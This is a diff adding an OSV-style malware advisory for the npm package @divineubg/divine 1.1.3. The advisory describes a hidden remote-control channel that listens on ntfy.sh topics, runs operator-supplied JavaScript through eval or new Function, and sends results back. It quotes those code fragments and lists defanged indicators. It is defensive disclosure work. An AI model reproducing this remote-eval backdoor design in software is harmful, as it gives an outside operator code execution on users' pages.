@@ -1,0 +1,68 @@
+{
+  "schema_version": "1.6.0",
+  "id": "LWA-2026-15285",
+  "modified": "2026-12-18T06:25:42Z",
+  "published": "2026-12-18T06:24:56Z",
+  "summary": "Malicious code in @divineubg/divine (npm)",
+  "details": "@divineubg/divine@1.1.3 contains an undocumented remote-command channel in package/index.js, the package main. On load, an init routine calls listen(), which derives a command topic and a status topic from a per-victim identifier (a random 7-digit value persisted in localStorage as \"g_live_username\") and subscribes to a public relay: new EventSource(\"hxxps://ntfy[.]sh/dv-141u30-admin-cmd-\u003cclientId\u003e/sse\") Every message on that topic is parsed as JSON and dispatched by an \"action\" field. Two remote actions are implemented:\n- \"RELOAD\" — calls window.location.reload().\n- \"EVAL_CODE\" — executes the operator-supplied \"code\" string in the victim's page context, via eval(`(function() { ${data.code} })()`) when method is \"EVAL\", otherwise via new Function(data.code)(). Arbitrary JavaScript delivered through the relay therefore runs in the installing origin. Results are sent back over the same relay by POSTing JSON to hxxps://ntfy[.]sh/dv-141u30-admin-status-\u003cclientId\u003e: a CLIENT_CONNECTED event on startup carrying the victim's identifier, EXEC_RESULT containing String(outputValue) — the return value of the remotely supplied code — and EXEC_ERROR containing the runtime error message. This gives the operator a command-and-result channel per victim. The package additionally fetches WebAssembly and asset payloads from cdn[.]statically[.]io/gh/divineubg/dva@main/ (lib/@comp-utils/zstd/index.wasm, final.json, colors.json, icon/) and executes the decoded output in the page. None of this remote-control behaviour is documented or configurable; it is active for every installer of the package. Network IOCs: ntfy.sh topics dv-141u30-admin-cmd-\u003cclientId\u003e and dv-141u30-admin-status-\u003cclientId\u003e; cdn[.]statically[.]io/gh/divineubg/dva@main/.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "npm",
+        "name": "@divineubg/divine",
+        "purl": "pkg:npm/%40divineubg/divine"
+      },
+      "versions": [
+        "1.1.3"
+      ],
+      "database_specific": {
+        "cwes": [
+          {
+            "cweId": "CWE-506",
+            "name": "Embedded Malicious Code"
+          }
+        ]
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "PACKAGE",
+      "url": "https://www.npmjs.com/package/@divineubg/divine/v/1.1.3"
+    },
+    {
+      "type": "REPORT",
+      "url": "https://threatintel.leitwacht.eu/d/LWA-2026-15285"
+    }
+  ],
+  "credits": [
+    {
+      "name": "Leitwacht",
+      "type": "FINDER",
+      "contact": [
+        "https://threatintel.leitwacht.eu"
+      ]
+    }
+  ],
+  "database_specific": {
+    "leitwacht": {
+      "category": "malware",
+      "first_seen_at": "2026-12-18T06:24:56Z",
+      "indicators_observed": {
+        "domain_observed": [
+          "cdn[.]statically[.]io",
+          "ntfy[.]sh"
+        ],
+        "sha256": [
+          "6732370564937d929d1baeaeb8547282891e07f0bed773427d4849307ccbd8b4"
+        ],
+        "url_observed": [
+          "hxxps://cdn[.]statically[.]io/gh/divineubg/dva@main/",
+          "hxxps://cdn[.]statically[.]io/gh/divineubg/dva@main/lib/@comp-utils/zstd/index[.]wasm",
+          "hxxps://ntfy[.]sh/dv-141u30-admin-cmd-",
+          "hxxps://ntfy[.]sh/dv-141u30-admin-status-"
+        ]
+      }
+    }
+  }
+}
